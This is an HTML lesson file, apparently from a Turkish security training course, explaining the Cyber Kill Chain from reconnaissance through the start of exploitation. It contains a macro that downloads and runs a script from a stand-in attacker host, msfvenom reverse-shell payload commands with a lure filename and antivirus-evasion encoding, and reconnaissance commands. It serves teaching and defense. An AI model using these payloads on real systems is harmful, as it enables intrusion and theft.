@@ -1,0 +1,624 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Cyber Kill Chain</title>
+    <link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+    <nav id="menu"></nav>
+
+    <article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 1 / 10</div><h1>Giriş</h1></header><div class="training-markdown"><p>Siber güvenlik dünyasında, savunma stratejilerini etkili bir şekilde kurgulayabilmek için saldırganın zihniyetini ve izlediği yolu anlamak hayati önem taşır. <strong>Cyber Kill Chain</strong> (Siber Ölüm/Saldırı Zinciri), bu süreci modelleyen ve savunmacılara rehberlik eden en temel çerçevelerden biridir.</p>
+<h2 id="baslik-1" tabindex="-1">Cyber Kill Chain Nedir?</h2>
+<p>Cyber Kill Chain, 2011 yılında Lockheed Martin'in CSIRT (Computer Security Incident Response Team) ekibi tarafından geliştirilen, askeri "hedefleme zinciri" kavramının siber güvenliğe uyarlanmış halidir. Bu model, gelişmiş kalıcı tehditlerin (APT - Advanced Persistent Threat) ve karmaşık siber saldırıların anatomisini yedi ardışık aşamaya böler.</p>
+<p>Modelin temel varsayımı şudur: Bir saldırganın hedefine ulaşabilmesi için bu zincirdeki tüm aşamaları başarıyla tamamlaması gerekir. Buna karşılık, savunmacıların saldırıyı durdurmak için zinciri <strong>herhangi bir aşamada</strong> kırması yeterlidir.</p>
+<h2 id="baslik-2" tabindex="-1">Cyber Kill Chain'in Yedi Aşaması</h2>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Cyber Kill Chain'in Yedi Aşaması: büyüt"><img decoding="async" class="loading-image is-shown" alt="Cyber Kill Chain'in Yedi Aşaması" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/d85373ee-903f-4614-bc74-00a606e999a4/cyber-kill-chain-7320cf687.webp"></button></span></p>
+<p>Model, bir saldırıyı aşağıdaki yedi adımda tanımlar:</p>
+<ol>
+<li><strong>Keşif (Reconnaissance):</strong> Saldırganın hedef hakkında bilgi topladığı aşama.</li>
+<li><strong>Silahlanma (Weaponization):</strong> Tespit edilen zafiyetlere uygun zararlı yazılımın hazırlandığı aşama.</li>
+<li><strong>İletim (Delivery):</strong> Hazırlanan zararlı içeriğin hedefe gönderildiği aşama.</li>
+<li><strong>Sömürü (Exploitation):</strong> Zararlının hedef sistemdeki zafiyeti tetiklediği aşama.</li>
+<li><strong>Kurulum (Installation):</strong> Saldırganın sistemde kalıcı hale gelmek için arka kapı (backdoor) yerleştirdiği aşama.</li>
+<li><strong>Komuta ve Kontrol (Command and Control - C2):</strong> Ele geçirilen sistemin uzaktan yönetildiği aşama.</li>
+<li><strong>Hedef Üzerindeki Eylemler (Actions on Objectives):</strong> Veri hırsızlığı, şifreleme veya sabotaj gibi asıl amacın gerçekleştirildiği aşama.</li>
+</ol>
+<h2 id="baslik-3" tabindex="-1">İstihbarat Odaklı Savunma</h2>
+<p>Cyber Kill Chain, sadece bir analiz aracı değil, aynı zamanda <strong>İstihbarat Odaklı Savunma</strong> modelinin temelidir. Geleneksel savunma anlayışı "olay müdahalesi" (incident response) üzerine kuruluyken, bu model proaktif olmayı hedefler.</p>
+<p>Saldırganlar genellikle araçlarını veya altyapılarını tekrar kullanırlar. Bir saldırı zincirinin analizinden elde edilen göstergeler (IP adresleri, dosya hash'leri, domain isimleri), gelecekteki saldırıları daha erken aşamalarda tespit etmek ve engellemek için kullanılabilir.</p>
+<h3 id="baslik-4" tabindex="-1">Savunmacının Avantajı</h3>
+<p>Saldırı zinciri kavramı, asimetrik siber savaşta savunmacıya bir avantaj sağlar:</p>
+<ul>
+<li><strong>Saldırgan:</strong> Başarılı olmak için her aşamada "doğru" olmalı ve fark edilmemelidir.</li>
+<li><strong>Savunmacı:</strong> Saldırıyı durdurmak için zinciri sadece <strong>tek bir yerden</strong> kırması yeterlidir.</li>
+</ul>
+<p>Örneğin, saldırgan mükemmel bir exploit (sömürü) hazırlamış olsa bile, eğer bu exploit'i hedefe iletemezse (iletim aşamasında engellenirse), saldırı başarısız olur.</p>
+<h2 id="baslik-5" tabindex="-1">Cyber Kill Chain Neden Eleştiriliyor?</h2>
+<p>Model endüstri standardı olsa da, bazı sınırlamaları vardır ve bu nedenle modern SOC operasyonlarında genellikle MITRE ATT&amp;CK gibi diğer çerçevelerle birlikte kullanılır.</p>
+<ul>
+<li><strong>Çevre Güvenliği Odaklılığı:</strong> Model, daha çok dışarıdan içeriye sızmaya çalışan saldırılara odaklanır. İç tehditleri (Insider Threat) tam kapsamaz.</li>
+<li><strong>Doğrusallık:</strong> Gerçek saldırılar her zaman doğrusal (1'den 7'ye) ilerlemeyebilir.</li>
+<li><strong>Eski Tehdit Modeli:</strong> Modern, bulut tabanlı ve kimlik odaklı saldırılarda bazı aşamalar (örneğin "Kurulum") atlanabilir veya farklı şekillenebilir.</li>
+</ul>
+<p>Buna rağmen, Cyber Kill Chain, siber güvenlik analistlerinin, SOC çalışanlarının ve sızma testi uzmanlarının (pentester) bilmesi gereken en temel metodolojidir. Sonraki bölümlerde bu aşamaları teknik detaylarıyla inceleyeceğiz.</p></div>
+</article>
+
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 2 / 10</div><h1>Keşif (Reconnaissance)</h1></header><div class="training-markdown"><p>Cyber Kill Chain'in ilk aşaması olan <strong>Keşif (Reconnaissance)</strong>, saldırganın hedefi belirlediği, hedef hakkında bilgi topladığı ve saldırı stratejisini planladığı aşamadır. Bu aşama, tüm saldırı sürecinin temelini oluşturur; saldırgan ne kadar çok ve doğru bilgi toplarsa, saldırının başarı şansı o kadar artar.</p>
+<p>Keşif aşaması teknik olarak iki ana kategoriye ayrılır: <strong>Pasif Keşif</strong> ve <strong>Aktif Keşif</strong>.</p>
+<h2 id="baslik-1" tabindex="-1">1. Pasif Keşif (Passive Reconnaissance)</h2>
+<p>Pasif keşif, saldırganın hedef sistemlerle doğrudan etkileşime girmeden bilgi topladığı yöntemdir. Hedefin sunucularına doğrudan paket gönderilmez, bu nedenle güvenlik duvarları (Firewall) veya IDS/IPS sistemleri tarafından tespit edilmesi çok zordur. Bilgiler genellikle halka açık kaynaklardan (OSINT - Open Source Intelligence) elde edilir.</p>
+<h3 id="baslik-2" tabindex="-1">Hedefler</h3>
+<ul>
+<li>Çalışan e-posta adresleri ve isimleri.</li>
+<li>Kullanılan teknolojiler (iş ilanlarından veya LinkedIn profillerinden).</li>
+<li>Alt alan adları (Subdomains).</li>
+<li>DNS kayıtları.</li>
+<li>IP adres blokları.</li>
+</ul>
+<h3 id="baslik-3" tabindex="-1">Kullanılan Araçlar ve Teknikler</h3>
+<h4 id="baslik-4" tabindex="-1">Arama Motorları ve Google Dorking</h4>
+<p>Saldırganlar, Google gibi arama motorlarını kullanarak hedef hakkında hassas bilgileri ifşa eden dosyaları bulabilirler.</p>
+<p>Örnek bir Google Dork sorgusu (hedef-site.com üzerindeki PDF dosyalarını arar):</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Google Dork Örneği</span></div><pre><code>site:target-site.com filetype:pdf</code></pre></div>
+<h4 id="baslik-5" tabindex="-1">TheHarvester</h4>
+<p><code>theHarvester</code>, e-posta adresleri, alt alan adları, ana bilgisayar adları, çalışan isimleri, açık portlar ve banner'ları toplamak için kullanılan popüler bir OSINT aracıdır.</p>
+<p>Terminal üzerinde kullanımı aşağıdaki gibidir:</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">theHarvester Kullanımı</span></div><pre><code>theHarvester <span class="tok-flag">-d</span> target-site.com <span class="tok-flag">-l</span> <span class="tok-num">500</span> <span class="tok-flag">-b</span> google</code></pre></div>
+<p>Bu komut <code>target-site.com</code> alan adı için Google üzerinde ilk 500 sonucu tarar.</p>
+<p><strong>Örnek Çıktı:</strong></p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">theHarvester Çıktısı</span></div><pre><code>[*] Target: target-site.com
+[*] Searching Google...
+[*] Search results:
+---------------------
+Emails found:
+admin@target-site.com
+info@target-site.com
+john.doe@target-site.com
+
+Hosts found:
+mail.target-site.com: <span class="tok-num">192.168.1.10</span>
+vpn.target-site.com: <span class="tok-num">192.168.1.11</span>
+dev.target-site.com: <span class="tok-num">192.168.1.12</span></code></pre></div>
+<h4 id="baslik-6" tabindex="-1">Shodan</h4>
+<p>Shodan, internete bağlı cihazları (web kameraları, sunucular, IoT cihazları vb.) tarayan bir arama motorudur. Saldırganlar, hedef kuruma ait açık portları, zafiyetli servisleri ve sunucu banner bilgilerini Shodan üzerinden pasif olarak elde edebilirler.</p>
+<p>Örnek bir Shodan CLI sorgusu (belirli bir organizasyona ait IP'leri listeler):</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Shodan CLI</span></div><pre><code>shodan search org:<span class="tok-str">"Target Organization"</span></code></pre></div>
+<h2 id="baslik-7" tabindex="-1">2. Aktif Keşif (Active Reconnaissance)</h2>
+<p>Aktif keşif, saldırganın hedef sistemlerle doğrudan iletişime geçerek bilgi topladığı yöntemdir. Bu aşamada hedef sisteme paketler gönderilir ve dönen cevaplar analiz edilir. Bu işlem, hedef sistemin loglarında iz bırakır ve güvenlik cihazları tarafından tespit edilme riski taşır.</p>
+<h3 id="baslik-8" tabindex="-1">Hedefler</h3>
+<ul>
+<li>Açık portların tespiti.</li>
+<li>Servis sürümlerinin belirlenmesi (Banner Grabbing).</li>
+<li>İşletim sistemi tespiti (OS Fingerprinting).</li>
+<li>Ağ topolojisinin haritalanması.</li>
+</ul>
+<h3 id="baslik-9" tabindex="-1">Kullanılan Araçlar ve Teknikler</h3>
+<h4 id="baslik-10" tabindex="-1">Nmap (Network Mapper)</h4>
+<p>Nmap, ağ tarama ve zafiyet tespiti için kullanılan en popüler araçtır.</p>
+<p><strong>Temel Port Tarama:</strong></p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Nmap SYN Scan</span></div><pre><code>nmap <span class="tok-flag">-sS</span> <span class="tok-flag">-p-</span> <span class="tok-num">192.168.1.10</span></code></pre></div>
+<p><code>-sS</code>: SYN Scan (Yarı açık tarama). TCP el sıkışmasını tamamlamaz, bu nedenle daha gizlidir.
+<code>-p-</code>: 65535 portun tamamını tarar.</p>
+<p><strong>Versiyon ve İşletim Sistemi Tespiti:</strong></p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Nmap Versiyon Tespiti</span></div><pre><code>nmap <span class="tok-flag">-sV</span> <span class="tok-flag">-O</span> <span class="tok-num">192.168.1.10</span></code></pre></div>
+<p><code>-sV</code>: Açık portlarda çalışan servislerin versiyonlarını tespit eder.
+<code>-O</code>: İşletim sistemini tahmin etmeye çalışır.</p>
+<p><strong>Örnek Çıktı:</strong></p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Nmap Çıktısı</span></div><pre><code>PORT     STATE SERVICE VERSION
+<span class="tok-num">21</span>/tcp   open  ftp     vsftpd <span class="tok-num">2.3</span>.<span class="tok-num">4</span>
+<span class="tok-num">80</span>/tcp   open  http    Apache httpd <span class="tok-num">2.4</span>.<span class="tok-num">41</span> ((Ubuntu))
+<span class="tok-num">443</span>/tcp  open  https   Apache httpd <span class="tok-num">2.4</span>.<span class="tok-num">41</span> ((Ubuntu))
+Running: Linux <span class="tok-num">4</span>.X</code></pre></div>
+<p>Bu çıktıdaki <code>vsftpd 2.3.4</code> bilgisi, saldırgan için kritik bir bilgidir çünkü bu sürümün bilinen bir arka kapı zafiyeti (Backdoor Command Execution) vardır.</p>
+<h4 id="baslik-11" tabindex="-1">Web Dizin Tarama (Gobuster / Dirb)</h4>
+<p>Web sunucularında gizli dizinleri ve dosyaları bulmak için kullanılır.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Gobuster Kullanımı</span></div><pre><code>gobuster dir <span class="tok-flag">-u</span> <span class="tok-url">http://target-site.com</span> <span class="tok-flag">-w</span> /usr/share/wordlists/dirb/common.txt</code></pre></div>
+<h2 id="baslik-12" tabindex="-1">Keşif Aşamasında Savunma</h2>
+<p>Keşif aşamasını tamamen engellemek zordur çünkü pasif keşif genellikle kurumun kontrolü dışındaki kaynaklardan yapılır. Ancak aşağıdaki önlemler alınabilir:</p>
+<ol>
+<li><strong>Bilgi Sızıntısını Önleme:</strong> Kurumsal web sitelerinde, iş ilanlarında ve sosyal medyada gereğinden fazla teknik detay (kullanılan firewall markası, sunucu sürümü vb.) paylaşılmamalıdır.</li>
+<li><strong>Whois Gizliliği:</strong> Alan adı kayıt bilgilerinin gizlenmesi.</li>
+<li><strong>Hata Mesajları:</strong> Web uygulamalarının detaylı hata mesajları (stack trace) döndürmesi engellenmelidir.</li>
+<li><strong>Log İzleme:</strong> Aktif tarama girişimleri (Nmap taramaları) Firewall ve IDS/IPS loglarından tespit edilmeli ve IP adresleri engellenmelidir.</li>
+</ol></div>
+</article>
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 3 / 10</div><h1>Silahlanma (Weaponization)</h1></header><div class="training-markdown"><p>Keşif aşamasında hedef hakkında yeterli bilgi (kullanılan işletim sistemi, açık portlar, zafiyetli uygulamalar, çalışan e-posta adresleri vb.) toplandıktan sonra, saldırgan <strong>Silahlanma (Weaponization)</strong> aşamasına geçer. Bu aşama, saldırganın tespit ettiği zafiyeti kullanabilecek bir "exploit" (sömürü kodu) ile, hedef sisteme erişim sağlayacak "payload"ı (zararlı yük) birleştirdiği aşamadır.</p>
+<p>Kısaca: <strong>Exploit + Payload = Silah (Weapon)</strong></p>
+<p>Bu aşama genellikle saldırganın kendi yerel ortamında gerçekleşir, yani hedef sistemle henüz bir temas yoktur.</p>
+<h2 id="baslik-1" tabindex="-1">Temel Kavramlar</h2>
+<h3 id="baslik-2" tabindex="-1">Exploit (Sömürü Kodu)</h3>
+<p>Hedef sistemdeki bir zafiyeti (yazılım hatası, konfigürasyon eksiği vb.) tetikleyerek sistemin beklenmedik şekilde davranmasını sağlayan koddur.</p>
+<h3 id="baslik-3" tabindex="-1">Payload (Zararlı Yük)</h3>
+<p>Exploit başarıyla çalıştıktan sonra hedef sistemde çalıştırılacak olan asıl zararlı koddur. Amacı genellikle sisteme kalıcı erişim sağlamak, veri çalmak veya sistemi kontrol etmektir.</p>
+<ul>
+<li><strong>Reverse Shell:</strong> Hedef makinenin, saldırganın makinesine bağlanmasını sağlar. (Genellikle Firewall'lar giden trafiğe daha az kısıtlama koyduğu için tercih edilir.)</li>
+<li><strong>Bind Shell:</strong> Hedef makinede bir port açar ve saldırganın bu porta bağlanmasını bekler.</li>
+</ul>
+<h2 id="baslik-4" tabindex="-1">Silahlanma Türleri ve Dosya Formatları</h2>
+<p>Saldırganlar, payload'larını hedefin güvenlik önlemlerini aşacak ve kullanıcıyı kandıracak dosya formatlarına gizlerler.</p>
+<h3 id="baslik-5" tabindex="-1">1. Ofis Dokümanları (Makrolar)</h3>
+<p>Microsoft Office dosyaları (Word, Excel) içine gömülen VBA (Visual Basic for Applications) makroları, siber saldırılarda en sık kullanılan silahlanma yöntemlerinden biridir. Kullanıcı dosyayı açıp "İçeriği Etkinleştir" dediğinde zararlı kod çalışır.</p>
+<p><strong>Örnek VBA Makro (Kavramsal):</strong></p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">VBA Macro Örneği</span></div><pre><code>Sub AutoOpen()
+    Dim shell As Object
+    Set shell = CreateObject("WScript.Shell")
+    shell.Run "powershell.exe -nop -w hidden -c IEX(New-Object Net.WebClient).DownloadString('<span class="tok-url">http://attacker-site.com/payload.ps1</span>')"
+End Sub</code></pre></div>
+<p><em>Bu kod, belge açıldığında arka planda PowerShell çalıştırarak saldırganın sunucusundan bir script indirip çalıştırır.</em></p>
+<h3 id="baslik-6" tabindex="-1">2. PDF Dosyaları</h3>
+<p>PDF okuyucularındaki zafiyetlerden yararlanan veya içine gömülü JavaScript barındıran dosyalar.</p>
+<h3 id="baslik-7" tabindex="-1">3. HTA (HTML Application) ve Script Dosyaları</h3>
+<p>Windows sistemlerde <code>.hta</code>, <code>.js</code>, <code>.vbs</code> gibi uzantılar doğrudan çalıştırılabilir dosyalardır ve genellikle sistem komutlarını çalıştırma yetkisine sahiptirler.</p>
+<h2 id="baslik-8" tabindex="-1">Payload Oluşturma Araçları</h2>
+<p>Saldırganlar, silahlanma aşamasında çeşitli otomatize araçlar kullanırlar. Bunların en popüleri <strong>Metasploit Framework</strong> ve onun payload üretim aracı olan <strong>Msfvenom</strong>'dur.</p>
+<h3 id="baslik-9" tabindex="-1">Msfvenom ile Payload Oluşturma</h3>
+<p>Aşağıdaki örnek, Windows bir hedef için, saldırgana geri bağlantı (reverse connection) kuracak zararlı bir <code>.exe</code> dosyası oluşturur.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Msfvenom Kullanımı</span></div><pre><code>msfvenom <span class="tok-flag">-p</span> windows/x64/meterpreter/reverse_tcp LHOST=<span class="tok-num">192.168.1.5</span> LPORT=<span class="tok-num">4444</span> <span class="tok-flag">-f</span> exe <span class="tok-flag">-o</span> invoice_update.exe</code></pre></div>
+<ul>
+<li><code>-p windows/x64/meterpreter/reverse_tcp</code>: Payload türü (Windows 64-bit, Meterpreter reverse shell).</li>
+<li><code>LHOST=192.168.1.5</code>: Saldırganın IP adresi (Listening Host).</li>
+<li><code>LPORT=4444</code>: Saldırganın dinleyeceği port (Listening Port).</li>
+<li><code>-f exe</code>: Çıktı formatı (Executable).</li>
+<li><code>-o invoice_update.exe</code>: Oluşturulan dosyanın adı (Kurbanı kandırmak için "fatura güncellemesi" gibi isimlendirilmiştir).</li>
+</ul>
+<h3 id="baslik-10" tabindex="-1">Web Payload Örneği (PHP)</h3>
+<p>Eğer hedef bir web sunucusu ise, PHP tabanlı bir payload hazırlanabilir:</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Msfvenom PHP Payload</span></div><pre><code>msfvenom <span class="tok-flag">-p</span> php/meterpreter_reverse_tcp LHOST=<span class="tok-num">192.168.1.5</span> LPORT=<span class="tok-num">4444</span> <span class="tok-flag">-f</span> raw &gt; shell.php</code></pre></div>
+<h2 id="baslik-11" tabindex="-1">Obfuscation (Karartma/Gizleme)</h2>
+<p>Güvenlik cihazları (Antivirus, EDR) bilinen payload imzalarını (signature) kolayca tespit edebilir. Bu nedenle saldırganlar, kodlarını gizlemek için <strong>Obfuscation</strong> teknikleri kullanırlar.</p>
+<ul>
+<li><strong>Encoding:</strong> Kodu Base64, Hex gibi formatlara çevirme.</li>
+<li><strong>Packing:</strong> Çalıştırılabilir dosyayı sıkıştırma ve şifreleme (örn: UPX).</li>
+<li><strong>Encryption:</strong> Zararlı kodun bellekte çözülüp çalıştırılmasını sağlama.</li>
+</ul>
+<p>Örneğin, <code>shikata_ga_nai</code> kodlayıcısı (encoder) kullanılarak payload'ın imzası değiştirilebilir:</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Msfvenom Encoding</span></div><pre><code>msfvenom <span class="tok-flag">-p</span> windows/meterpreter/reverse_tcp LHOST=<span class="tok-num">192.168.1.5</span> LPORT=<span class="tok-num">4444</span> <span class="tok-flag">-e</span> x86/shikata_ga_nai <span class="tok-flag">-i</span> <span class="tok-num">5</span> <span class="tok-flag">-f</span> exe <span class="tok-flag">-o</span> encoded_payload.exe</code></pre></div>
+<p><code>-i 5</code>: Kodlama işleminin 5 kez tekrarlanacağını belirtir.</p>
+<h2 id="baslik-12" tabindex="-1">Silahlanma Aşamasında Savunma</h2>
+<p>Bu aşama saldırganın kendi sistemlerinde gerçekleştiği için doğrudan tespit edilmesi imkansızdır. Ancak, üretilen "silahların" analizi savunma için kritiktir:</p>
+<ol>
+<li><strong>Tehdit İstihbaratı:</strong> Yeni çıkan exploit kitleri ve malware tekniklerini takip etmek.</li>
+<li><strong>Dosya Analizi:</strong> Şüpheli dosyaların Sandbox ortamında analiz edilmesi.</li>
+<li><strong>E-posta Güvenliği:</strong> Makro içeren ofis dosyalarının veya şüpheli uzantıların (.exe, .scr, .vbs) e-posta ağ geçidinde (Email Gateway) engellenmesi.</li>
+</ol></div>
+</article>
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 4 / 10</div><h1>İletim (Delivery)</h1></header><div class="training-markdown"><p><strong>İletim (Delivery)</strong> aşaması, Silahlanma aşamasında hazırlanan zararlı içeriğin (weaponized payload) hedefe ulaştırıldığı kritik adımdır. Saldırganın amacı, hazırladığı zararlıyı kurbanın sistemine sokmak veya kurbanın bu zararlıyı çalıştırmasını sağlamaktır.</p>
+<p>Bu aşama, saldırının sanal dünyadan (saldırganın bilgisayarı) hedefin dünyasına (kurbanın ağı/bilgisayarı) geçiş yaptığı ilk temas noktasıdır.</p>
+<h2 id="baslik-1" tabindex="-1">İletim Yöntemleri</h2>
+<h3 id="baslik-2" tabindex="-1">1. E-posta Yoluyla İletim (Phishing)</h3>
+<p>En yaygın iletim yöntemidir. Saldırganlar, meşru bir kurumdan geliyormuş gibi görünen e-postalar hazırlayarak kurbanı kandırmaya çalışırlar.</p>
+<ul>
+<li><strong>Zararlı Ekler:</strong> Fatura, dekont, CV gibi görünen zararlı dosyalar (PDF, Word, ZIP, EXE).</li>
+<li><strong>Zararlı Linkler:</strong> Kullanıcıyı sahte bir giriş sayfasına (Credential Harvesting) veya zararlı yazılımın otomatik indiği bir siteye yönlendiren linkler.</li>
+</ul>
+<h4 id="baslik-3" tabindex="-1">E-posta Başlık (Header) Analizi</h4>
+<p>Bir e-postanın sahte olup olmadığını anlamak için başlık bilgileri incelenir.</p>
+<ul>
+<li><strong>SPF (Sender Policy Framework):</strong> Gönderen IP adresinin, domain adına e-posta göndermeye yetkili olup olmadığını kontrol eder.</li>
+<li><strong>DKIM (DomainKeys Identified Mail):</strong> E-postanın içeriğinin yolda değiştirilmediğini dijital imza ile doğrular.</li>
+<li><strong>DMARC:</strong> SPF ve DKIM sonuçlarına göre e-postaya ne yapılacağını (karantina, red, kabul) belirler.</li>
+</ul>
+<p><strong>Örnek Şüpheli Header Analizi:</strong></p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Email Header Örneği</span></div><pre><code>Return-Path: &lt;attacker@bad-domain.com&gt;
+Received: from mail.bad-domain.com (<span class="tok-num">10.0.0.5</span>)
+From: "CEO Support" &lt;admin@legit-company.com&gt;
+Subject: URGENT: Invoice Payment Overdue
+X-Mailer: PHP/<span class="tok-num">7.4</span></code></pre></div>
+<p><em>Analiz:</em> <code>From</code> kısmında meşru şirket adı yazsa da <code>Return-Path</code> farklı bir domaini gösteriyor. Ayrıca <code>X-Mailer: PHP</code> başlığı, bu e-postanın bir Outlook veya Gmail istemcisi yerine, bir PHP scripti (muhtemelen bir toplu mail aracı) tarafından gönderildiğini işaret eder.</p>
+<h3 id="baslik-4" tabindex="-1">2. Web Yoluyla İletim (Drive-by Download / Watering Hole)</h3>
+<ul>
+<li><strong>Drive-by Download:</strong> Kullanıcı zafiyetli bir web sitesini ziyaret ettiğinde, kullanıcının haberi olmadan (veya yanıltıcı bir pop-up ile) zararlı yazılımın bilgisayarına inmesi.</li>
+<li><strong>Watering Hole (Su Kenarı):</strong> Saldırgan, hedef kitlenin sıkça ziyaret ettiği (örneğin sektörel haber siteleri, yerel forumlar) meşru bir web sitesini hackler ve siteye zararlı kod yerleştirir. Hedef kitle bu siteyi ziyaret ettiğinde saldırıya uğrar.</li>
+</ul>
+<h3 id="baslik-5" tabindex="-1">3. USB / Harici Medya (Baiting)</h3>
+<p>Saldırganlar, üzerine "Maaşlar", "Gizli" gibi etiketler yapıştırılmış USB bellekleri şirketin otoparkına veya lobisine bırakır. Meraklı bir çalışan USB'yi bilgisayarına taktığında zararlı yazılım otomatik olarak çalışır (USB Rubber Ducky veya Autorun).</p>
+<p><strong>USB Rubber Ducky:</strong>
+Klavye gibi davranan bir USB cihazıdır. Bilgisayara takıldığı anda, önceden programlanmış klavye tuşlarına (örneğin <code>Windows + R</code>, <code>cmd</code>, <code>powershell payload</code>) ışık hızında basarak saniyeler içinde zararlı kodu çalıştırır.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="3. USB / Harici Medya (Baiting): büyüt"><img decoding="async" class="loading-image is-shown" alt="3. USB / Harici Medya (Baiting)" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/9797c7b9-a4d6-4125-8ecd-af992be7ca3e/usb-rubber-ducky-3c2fa8b00.webp"></button></span></p>
+<h2 id="baslik-6" tabindex="-1">İletim Aşaması Örnek Senaryosu</h2>
+<p>Saldırgan, bir şirketin İnsan Kaynakları (İK) departmanını hedef alır.</p>
+<ol>
+<li><strong>Hazırlık:</strong> <code>cv-john-doe.doc</code> isimli, içinde zararlı makro bulunan bir Word dosyası hazırlar.</li>
+<li><strong>İletim:</strong> <code>applicant@freemail.com</code> adresinden İK müdürüne "İş Başvurusu" konulu bir e-posta atar.</li>
+<li><strong>İçerik:</strong> "Merhaba, açık pozisyonunuz için CV'im ektedir. Saygılarımla."</li>
+</ol>
+<p>Eğer İK müdürü bu e-postayı açıp ekteki dosyayı indirirse, "İletim" aşaması başarılı olmuş demektir.</p>
+<h2 id="baslik-7" tabindex="-1">İletim Aşamasında Tespit ve Savunma</h2>
+<p>Bu aşama, savunmacıların saldırıyı engellemek için en büyük şansa sahip olduğu aşamalardan biridir.</p>
+<h3 id="baslik-8" tabindex="-1">1. E-posta Güvenlik Ağ Geçitleri (Email Security Gateway)</h3>
+<ul>
+<li>Gelen e-postaların eklerini Sandbox ortamında analiz etmek.</li>
+<li>SPF, DKIM, DMARC kontrollerini zorunlu kılmak.</li>
+<li>Link analizi ve yeniden yazma (URL Rewriting).</li>
+</ul>
+<h3 id="baslik-9" tabindex="-1">2. Web Proxy ve URL Filtreleme</h3>
+<ul>
+<li>Bilinen zararlı domainlere ve IP adreslerine erişimi engellemek.</li>
+<li>Kategorizasyonu olmayan veya "yeni kayıt edilmiş" (newly registered) domainleri engellemek.</li>
+</ul>
+<h3 id="baslik-10" tabindex="-1">3. Kullanıcı Farkındalık Eğitimleri</h3>
+<ul>
+<li>Çalışanlara şüpheli e-postaları nasıl tanıyacaklarını, kaynağı bilinmeyen USB'leri takmamaları gerektiğini öğretmek.</li>
+<li>Düzenli oltalama (phishing) simülasyonları yapmak.</li>
+</ul>
+<h3 id="baslik-11" tabindex="-1">4. USB Kısıtlamaları</h3>
+<ul>
+<li>Kurumsal bilgisayarlarda USB portlarının veri transferine kapatılması veya sadece onaylı cihazlara izin verilmesi.</li>
+</ul></div>
+</article>
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 5 / 10</div><h1>Sömürü (Exploitation)</h1></header><div class="training-markdown"><p>İletim aşaması başarılı olduktan sonra sıra <strong>Sömürü (Exploitation)</strong> aşamasına gelir. Bu aşama, hedef sisteme ulaşan zararlı içeriğin (weaponized payload), sistemdeki bir zafiyeti (vulnerability) tetikleyerek kod çalıştırma yetkisi kazandığı andır.</p>
+<p>Sömürü, saldırganın "ayağını kapıdan içeri attığı" andır.</p>
+<h2 id="baslik-1" tabindex="-1">Zafiyet Türleri</h2>
+<p>Saldırganlar sömürü için genellikle CVE (Common Vulnerabilities and Exposures) numarası ile tanımlanmış bilinen zafiyetleri veya henüz keşfedilmemiş (Zero-day) zafiyetleri kullanırlar.</p>
+<h3 id="baslik-2" tabindex="-1">1. İşletim Sistemi ve Servis Zafiyetleri</h3>
+<p>Örneğin, Windows SMB protokolündeki bir zafiyet (MS17-010 - EternalBlue), WannaCry fidye yazılımı saldırısında kullanılmıştır. Bu zafiyet, uzaktan kod çalıştırmaya (RCE - Remote Code Execution) izin verir.</p>
+<h3 id="baslik-3" tabindex="-1">2. Web Uygulama Zafiyetleri</h3>
+<p>Web uygulamaları üzerindeki girdilerin (input) doğru filtrelenmemesi sonucu oluşur.</p>
+<ul>
+<li><strong>SQL Injection (SQLi):</strong> Veritabanı sorgularına müdahale.</li>
+<li><strong>Cross-Site Scripting (XSS):</strong> Kullanıcı tarayıcısında kod çalıştırma.</li>
+<li><strong>Remote Code Execution (RCE):</strong> Web sunucusu üzerinde komut çalıştırma.</li>
+</ul>
+<h3 id="baslik-4" tabindex="-1">3. İstemci Taraflı Zafiyetler (Client-Side)</h3>
+<p>Tarayıcılar, PDF okuyucular, Java, Flash veya Office yazılımlarındaki hatalar. Kullanıcının zararlı bir dosyayı açmasıyla tetiklenir.</p>
+<h2 id="baslik-5" tabindex="-1">Teknik Analiz: Sömürü Nasıl Gerçekleşir?</h2>
+<p>Bir web uygulaması üzerindeki <strong>Command Injection</strong> (Komut Enjeksiyonu) zafiyetini inceleyelim.</p>
+<h3 id="baslik-6" tabindex="-1">Senaryo</h3>
